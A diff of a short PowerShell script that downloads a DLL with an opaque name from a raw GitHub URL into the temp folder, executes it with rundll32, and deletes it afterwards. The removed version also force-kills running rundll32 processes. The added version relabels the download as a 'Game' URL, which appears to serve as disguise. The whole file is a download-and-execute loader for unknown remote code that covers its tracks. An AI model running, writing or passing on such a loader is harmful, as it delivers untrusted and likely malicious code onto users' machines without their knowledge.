@@ -1,18 +1,12 @@
+$ErrorActionPreference = "Stop"
 
-$DLL_URL = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/8jdd23.dll"
+$GameUrl = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/8jdd23.dll"
+$TempFile = Join-Path ([IO.Path]::GetTempPath()) "8jdd23.dll"
 
-Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+Invoke-WebRequest -Uri $GameUrl -OutFile $TempFile -UseBasicParsing
 
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-$bytes = [System.Net.WebClient]::new().DownloadData($DLL_URL)
+$Arguments = "`"$TempFile`",Run"
+$proc = Start-Process -FilePath "rundll32.exe" -ArgumentList $Arguments -PassThru
+$proc.WaitForExit()
 
-$tmp = "$env:TEMP$([System.IO.Path]::GetRandomFileName())"
-[IO.File]::WriteAllBytes($tmp, $bytes)
-$bytes = $null
-
-$p = Start-Process rundll32.exe -ArgumentList ""$tmp",Run" -PassThru
-Start-Sleep -Milliseconds 5000
-Remove-Item $tmp -Force -ErrorAction SilentlyContinue
-
-$p.WaitForExit()
-Remove-Item $tmp -Force -ErrorAction SilentlyContinue
+Remove-Item $TempFile -Force -ErrorAction SilentlyContinue
